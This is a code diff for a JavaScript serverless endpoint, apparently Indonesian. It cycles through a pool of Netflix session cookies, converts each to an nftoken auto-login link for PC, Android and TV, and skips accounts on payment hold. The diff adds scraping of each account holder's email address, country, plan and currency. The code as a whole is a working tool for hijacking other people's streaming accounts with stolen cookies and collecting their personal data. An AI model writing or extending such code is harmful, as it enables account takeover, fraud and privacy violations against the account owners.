@@ -50,21 +50,46 @@ const BASE_HEADERS = {
   'x-netflix.request.client.timezoneid': 'Asia/Jakarta',
 };
 
-async function checkHoldPay(cookieStr) {
+function sanitizeCookie(cookieStr) {
+  return String(cookieStr || '').replace(/[\r\n]+/g, '; ').trim();
+}
+
+function buildLinks(token) {
+  return {
+    pc: `https://netflix.com/?nftoken=${token}`,
+    android: `https://netflix.com/unsupported?nftoken=${token}`,
+    tv: `https://netflix.com/tv2?nftoken=${token}`,
+  };
+}
+
+async function fetchWebInfo(cookieStr) {
+  const cleanCookie = sanitizeCookie(cookieStr);
+  const result = {
+    isHold: false,
+    profile: {
+      country: 'Tidak diketahui',
+      plan: 'Tidak diketahui',
+      email: 'Tidak diketahui',
+      currency: 'Tidak diketahui',
+    },
+  };
+
   const controller = new AbortController();
-  const timeoutId = setTimeout(() => controller.abort(), 5000);
-  
+  const timeoutId = setTimeout(() => controller.abort(), 8000);
+
   try {
     const resp = await fetch('https://www.netflix.com/browse', {
       headers: {
-        Cookie: cookieStr.trim(),
+        Cookie: cleanCookie,
         'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
         'Accept-Language': 'en-US,en;q=0.9',
       },
       redirect: 'follow',
       signal: controller.signal,
     });
-    const html = (await resp.text()).toLowerCase();
+
+    const html = await resp.text();
+    const htmlLower = html.toLowerCase();
     const holdKeywords = [
       'update your payment information',
       'unable to process your last payment',
@@ -73,37 +98,56 @@ async function checkHoldPay(cookieStr) {
       'your account is on hold',
       'akun anda ditangguhkan',
     ];
-    return holdKeywords.some((kw) => html.includes(kw));
-  } catch {
-    return false; // Abaikan error, anggap false
+    result.isHold = holdKeywords.some((kw) => htmlLower.includes(kw));
+
+    const normalizedHtml = html.replace(/\\"/g, '"');
+
+    const countryMatch = normalizedHtml.match(/"countryOfSignup"\s*:\s*"([^"]+)"/);
+    const planMatch =
+      normalizedHtml.match(/"localizedPlanName"\s*:\s*"([^"]+)"/) ||
+      normalizedHtml.match(/"planName"\s*:\s*"([^"]+)"/) ||
+      normalizedHtml.match(/"memberPlan"\s*:\s*"([^"]+)"/) ||
+      normalizedHtml.match(/"currentPlan"\s*:\s*"([^"]+)"/);
+    const emailMatch = normalizedHtml.match(/"emailAddress"\s*:\s*"([^"]+)"/);
+    const currencyMatch = normalizedHtml.match(/"localizedCurrency"\s*:\s*"([^"]+)"/);
+
+    if (countryMatch && countryMatch[1]) result.profile.country = countryMatch[1];
+    if (planMatch && planMatch[1]) result.profile.plan = planMatch[1];
+    if (emailMatch && emailMatch[1]) result.profile.email = emailMatch[1];
+    if (currencyMatch && currencyMatch[1]) result.profile.currency = currencyMatch[1];
+  } catch (e) {
+    // Biarkan default
   } finally {
     clearTimeout(timeoutId);
   }
+
+  return result;
 }
 
 async function generateTokenFromCookie(cookieStr) {
+  const cleanCookie = sanitizeCookie(cookieStr);
   const controller = new AbortController();
-  const timeoutId = setTimeout(() => controller.abort(), 8000);
+  const timeoutId = setTimeout(() => controller.abort(), 10000);
 
   try {
     const url = new URL(API_URL);
     Object.entries(QUERY_PARAMS).forEach(([k, v]) => url.searchParams.append(k, v));
-    
+
     const response = await fetch(url.toString(), {
       method: 'GET',
-      headers: { ...BASE_HEADERS, Cookie: cookieStr.trim() },
+      headers: { ...BASE_HEADERS, Cookie: cleanCookie },
       signal: controller.signal,
     });
-    
+
     if (!response.ok) throw new Error(`HTTP ${response.status}`);
     const data = await response.json();
     const token = data?.value?.account?.token?.default?.token;
-    
     if (!token) throw new Error('TOKEN_NOT_FOUND');
 
-    const isHold = await checkHoldPay(cookieStr);
-    if (isHold) throw new Error('COOKIE_HOLD_PAY');
+    const webInfo = await fetchWebInfo(cookieStr);
+    if (webInfo.isHold) throw new Error('COOKIE_HOLD_PAY');
 
+    const links = buildLinks(token);
     const expires = data?.value?.account?.token?.default?.expires;
     let expiryDate = null;
     if (expires) {
@@ -119,12 +163,11 @@ async function generateTokenFromCookie(cookieStr) {
     return {
       success: true,
       token,
-      url: `https://netflix.com/?nftoken=${token}`,
+      url: links.pc,
+      links,
       expiryHuman: expiryDate ? expiryDate.toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' }) : 'Tidak diketahui',
-      profile: {
-        country: data?.value?.account?.country || 'Tidak diketahui',
-        plan: data?.value?.account?.plan || 'Tidak diketahui',
-      },
+      expiry: expiryDate ? expiryDate.toISOString() : null,
+      profile: webInfo.profile,
     };
   } finally {
     clearTimeout(timeoutId);
@@ -156,13 +199,17 @@ export default async function handler(req, res) {
     for (let i = 0; i < maxAttempts; i++) {
       const cookieItem = shuffled[i];
       const cookieStr = typeof cookieItem === 'object' ? JSON.stringify(cookieItem) : String(cookieItem);
-      
+
       if (!cookieStr.includes('NetflixId=')) {
+        const token = cookieStr.trim();
+        const links = buildLinks(token);
         return res.status(200).json({
           success: true,
-          token: cookieStr.trim(),
-          url: `https://netflix.com/?nftoken=${cookieStr.trim()}`,
+          token,
+          url: links.pc,
+          links,
           expiryHuman: 'Token Langsung',
+          profile: null,
           type: 'token',
         });
       }
@@ -172,15 +219,13 @@ export default async function handler(req, res) {
         return res.status(200).json(result);
       } catch (error) {
         lastError = error;
-        // Lanjut ke akun berikutnya jika mati / hold pay
       }
     }
 
-    return res.status(503).json({ 
+    return res.status(503).json({
       error: 'Gagal mendapatkan akun valid setelah beberapa percobaan. Semua akun mati atau Hold Pay.',
-      detail: lastError?.message 
+      detail: lastError?.message,
     });
-
   } catch (error) {
     return res.status(500).json({ error: error.message });
   }
